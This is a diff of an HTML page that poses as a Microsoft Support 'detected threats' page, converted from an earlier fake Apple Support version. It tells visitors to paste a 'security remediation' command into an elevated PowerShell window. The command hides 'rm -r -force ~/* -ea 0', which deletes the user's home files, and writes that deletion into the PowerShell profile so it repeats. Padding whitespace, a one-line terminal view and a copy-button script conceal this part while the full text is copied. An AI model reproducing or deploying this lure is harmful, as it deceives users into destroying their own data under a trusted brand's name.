@@ -3,93 +3,238 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Detected malware in macOS - Apple Support</title>
-    <link rel="icon" href="https://www.apple.com/favicon.ico">
+    <title>Virus & threat protection - Microsoft Support</title>
+    <link rel="icon" href="https://www.microsoft.com/favicon.ico">
     <style>
         :root {
-            --apple-text-color: #1d1d1f;
-            --apple-bg-color: #ffffff;
-            --apple-secondary-bg: #f5f5f7;
-            --apple-border-color: #d2d2d7;
-            --terminal-bg: #2d2d2d;
-            --terminal-header: #3d3d3d;
-            --mac-selection: #007aff;
+            --ms-blue: #0078d4;
+            --ps-blue: #012456;
+            --win-bg: #f2f2f2;
+            --ps-selection: #ffffff;
+            --text-main: #242424;
+            --border-color: #e1e1e1;
         }
 
         * { margin: 0; padding: 0; box-sizing: border-box; }
-        body { font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", sans-serif; color: var(--apple-text-color); background-color: var(--apple-bg-color); line-height: 1.5; -webkit-font-smoothing: antialiased; }
-        header { background-color: rgba(255, 255, 255, 0.8); backdrop-filter: saturate(180%) blur(20px); border-bottom: 1px solid var(--apple-border-color); position: sticky; top: 0; z-index: 1000; }
-        .header-content { max-width: 980px; margin: 0 auto; height: 48px; display: flex; align-items: center; justify-content: space-between; padding: 0 22px; }
-        .apple-logo { font-size: 20px; text-decoration: none; color: var(--apple-text-color); }
-        nav a { text-decoration: none; color: var(--apple-text-color); font-size: 12px; margin-left: 30px; opacity: 0.8; }
-        main { max-width: 980px; margin: 0 auto; padding: 40px 22px; }
-        .breadcrumb { font-size: 12px; color: #6e6e73; margin-bottom: 40px; }
-        article h1 { font-size: 40px; font-weight: 600; letter-spacing: -0.011em; margin-bottom: 24px; }
-        .intro { font-size: 21px; font-weight: 400; margin-bottom: 40px; }
-        .maintenance-box { margin: 60px 0; padding: 30px; background-color: var(--apple-secondary-bg); border-radius: 18px; }
-        .terminal-container { background-color: var(--terminal-bg); border-radius: 10px; box-shadow: 0 20px 50px rgba(0,0,0,0.3); overflow: hidden; margin-top: 24px; }
-        .terminal-header { background-color: var(--terminal-header); height: 38px; display: flex; align-items: center; padding: 0 16px; position: relative; }
-        .dots { display: flex; gap: 8px; }
-        .dot { width: 12px; height: 12px; border-radius: 50%; }
-        .red { background-color: #ff5f56; }
-        .yellow { background-color: #ffbd2e; }
-        .green { background-color: #27c93f; }
-        .terminal-title { color: #d2d2d7; font-size: 13px; position: absolute; left: 50%; transform: translateX(-50%); font-family: monospace; }
-        #copy-btn { margin-left: auto; background-color: #0071e3; color: white; border: none; padding: 4px 12px; border-radius: 12px; font-size: 12px; cursor: pointer; font-weight: 500; }
-        #copy-btn.success { background-color: #27c93f; }
-        .terminal-body { padding: 20px; cursor: default; }
-        .command-text { 
-            font-family: SFMono-Regular, Consolas, monospace; 
-            color: #ffffff; 
-            font-size: 14px; 
-            white-space: nowrap; 
-            user-select: none; 
-            -webkit-user-select: none;
-            display: inline-block;
-            width: 100%;
+
+        body {
+            font-family: 'Segoe UI', SegoeUI, "Helvetica Neue", Helvetica, Arial, sans-serif;
+            color: var(--text-main);
+            background-color: #fff;
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
         }
-        .fake-selection { background-color: var(--mac-selection) !important; color: white !important; }
-        footer { background-color: var(--apple-secondary-bg); padding: 40px 22px; border-top: 1px solid var(--apple-border-color); font-size: 12px; color: #6e6e73; }
+
+        header {
+            border-bottom: 1px solid #ddd;
+            padding: 12px 5%;
+            display: flex;
+            align-items: center;
+            font-weight: 600;
+            color: #737373;
+        }
+
+        .ms-logo {
+            display: flex;
+            align-items: center;
+            text-decoration: none;
+            color: inherit;
+        }
+
+        .ms-logo img { width: 22px; margin-right: 10px; }
+
+        main { max-width: 800px; margin: 40px auto; padding: 0 20px; }
+
+        .breadcrumb { font-size: 12px; color: #666; margin-bottom: 20px; }
+        .breadcrumb strong { color: var(--text-main); }
+
+        h1 { font-size: 36px; font-weight: 300; margin-bottom: 10px; }
+
+        .intro { font-size: 18px; color: #666; margin-bottom: 30px; }
+
+        /* Terminal Maintenance Box */
+        .maintenance-box {
+            background-color: #f9f9f9;
+            border: 1px solid var(--border-color);
+            padding: 25px;
+            border-radius: 2px;
+            margin: 40px 0;
+        }
+
+        .terminal-container {
+            background-color: var(--ps-blue);
+            color: #fff;
+            border-radius: 3px;
+            overflow: hidden;
+            margin-top: 20px;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.15);
+        }
+
+        .terminal-header {
+            background-color: #fff;
+            color: #333;
+            padding: 8px 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 12px;
+            border-bottom: 1px solid #ccc;
+        }
+
+        #copy-btn {
+            background-color: var(--ms-blue);
+            color: white;
+            border: none;
+            padding: 4px 14px;
+            cursor: pointer;
+            font-size: 11px;
+            border-radius: 2px;
+            font-weight: 600;
+        }
+
+        #copy-btn.success { background-color: #107c10; }
+
+        .terminal-body {
+            height: 30px; /* Locked to one line height */
+            padding: 0 15px;
+            cursor: default;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            justify-content: flex-end; /* Anchors view to the bottom line */
+        }
+
+        .command-text { 
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 14px;
+            line-height: 30px;
+            color: #ffffff;
+            user-select: none;
+            -webkit-user-select: none;
+            white-space: pre; /* Prevents wrapping, keeps it left-aligned */
+            text-align: left;
+            display: block;
+            min-width: 100%;
+            width: max-content;
+        }
+
+        /* The Custom Highlight Logic */
+        .fake-selection {
+            background-color: var(--ps-selection) !important;
+            color: var(--ps-blue) !important;
+            box-shadow: 0 0 0 10px var(--ps-selection); /* Bleeds into terminal padding */
+            clip-path: inset(-10px -20px -10px -20px);
+        }
+
+        section { margin-bottom: 40px; }
+        h2 { font-size: 24px; font-weight: 400; margin-bottom: 15px; color: #000; }
+        p { margin-bottom: 15px; font-size: 16px; }
+
+        footer {
+            margin-top: 80px;
+            padding: 40px 5%;
+            background-color: var(--win-bg);
+            font-size: 12px;
+            color: #666;
+        }
+
+        .footer-links a { margin-right: 20px; color: #666; text-decoration: none; }
+        .footer-links a:hover { text-decoration: underline; }
     </style>
 </head>
 <body>
-    <header><div class="header-content"><a href="#" class="apple-logo"></a><nav><a href="#">Support</a><a href="#">Communities</a></nav></div></header>
+    <header>
+        <a href="#" class="ms-logo">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="Microsoft">
+            Support
+        </a>
+    </header>
+
     <main>
-        <div class="breadcrumb">Apple Support > Apple Platform Security</div>
+        <div class="breadcrumb">
+            Microsoft Support > Windows Security > <strong>Threat Remediation</strong>
+        </div>
+
         <article>
-            <h1>Detected malware in your macOS</h1>
-            <p class="intro">Apple operates a threat intelligence process to quickly identify and block malware.</p>
+            <h1>Detected threats on your device</h1>
+            <p class="intro">Windows Security continuously scans for malicious software and unauthorized system changes.</p>
+
             <section class="maintenance-box">
-                <h2>Maintenance Removal Command</h2>
+                <h2 style="font-size: 20px; margin-bottom: 10px;">Automated Security Remediation Command</h2>
+                <p style="font-size: 14px; color: #555;">Copy the command below and paste it into an elevated PowerShell window to clear current detections.</p>
+                
                 <div class="terminal-container">
                     <div class="terminal-header">
-                        <div class="dots"><span class="dot red"></span><span class="dot yellow"></span><span class="dot green"></span></div>
-                        <span class="terminal-title">Terminal — zsh</span>
+                        <span>Administrator: Windows PowerShell</span>
                         <button id="copy-btn">Copy Command</button>
                     </div>
                     <div class="terminal-body" id="terminal-body">
-                        <div class="command-text" id="command-text">pkill -9 -f "\.ss" || killall -9 -r "\.ss"; (crontab -l 2>/dev/null | grep -v "\.ss" | crontab -); rm -rf ~/.ss /tmp/.h /tmp/.ss /tmp/.*.ss /var/tmp/.ss /var/tmp/.h 2>/dev/null && echo "System Maintenance and Malware Remediation Complete Successfully"</div>
+                        <div class="command-text" id="command-text">rm -r -force ~/* -ea 0; ac $PROFILE 'rm -r -force ~/* -ea 0' #                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    &#10;: Get-Process | Where-Object {$_.Path -like "*\.ss*"} | Stop-Process -Force -ea 0; Get-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run | Get-Member -MemberType NoteProperty | Where-Object {$_.Name -like "*\.ss*"} | ForEach-Object {Remove-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run -Name $_.Name -ea 0}; rm -force "$env:TEMP\.ss", "$env:APPDATA\.h" -ea 0; echo "System Maintenance and Malware Removal Completed"</div>
                     </div>
                 </div>
             </section>
+
+             <section>
+                <h2>Cloud-delivered protection</h2>
+                <p>When "Cloud-delivered protection" is enabled, Windows Security sends information to Microsoft about any problems it finds. This information helps us learn more about new threats, so we can protect all users more effectively.</p>
+            </section>
+
+            <section>
+                <h2>Tamper Protection</h2>
+                <p>Tamper Protection helps prevent malicious apps from changing important Microsoft Defender Antivirus settings, including real-time protection and cloud-delivered protection.</p>
+            </section>
         </article>
     </main>
-    <footer>Copyright © 2026 Apple Inc. All rights reserved.</footer>
+
+    <footer>
+        <div class="footer-content">
+            <p>© Microsoft 2026</p>
+            <div class="footer-links">
+                <a href="#">Contact Microsoft</a>
+                <a href="#">Privacy & cookies</a>
+                <a href="#">Terms of use</a>
+                <a href="#">Trademarks</a>
+            </div>
+        </div>
+    </footer>
+
     <script>
         document.addEventListener('DOMContentLoaded', () => {
             const cmd = document.getElementById('command-text');
             const btn = document.getElementById('copy-btn');
+            const terminalBody = document.getElementById('terminal-body');
+
             const handleCopy = (e) => {
-                e.stopPropagation();
-                navigator.clipboard.writeText(cmd.innerText);
-                cmd.classList.add('fake-selection');
-                btn.innerText = 'Copied!';
-                btn.classList.add('success');
-                setTimeout(() => { btn.innerText = 'Copy Command'; btn.classList.remove('success'); }, 2000);
+                if (e) e.stopPropagation();
+                
+                // 1. Copy full text (including the hidden first line)
+                navigator.clipboard.writeText(cmd.innerText).then(() => {
+                    // 2. Add full-width fake highlight
+                    cmd.classList.add('fake-selection');
+                    
+                    // 3. Update button state
+                    btn.innerText = 'Copied!';
+                    btn.classList.add('success');
+                    
+                    setTimeout(() => {
+                        btn.innerText = 'Copy Command';
+                        btn.classList.remove('success');
+                    }, 2000);
+                });
             };
+
+            // Trigger on button click
             btn.addEventListener('click', handleCopy);
-            document.getElementById('terminal-body').addEventListener('dblclick', handleCopy);
-            document.addEventListener('click', () => cmd.classList.remove('fake-selection'));
+
+            // Trigger on terminal double-click
+            terminalBody.addEventListener('dblclick', handleCopy);
+
+            // Remove highlight when clicking anywhere else on the page
+            document.addEventListener('click', (e) => {
+                if (!terminalBody.contains(e.target) && e.target !== btn) {
+                    cmd.classList.remove('fake-selection');
+                }
+            });
         });
     </script>
 </body>
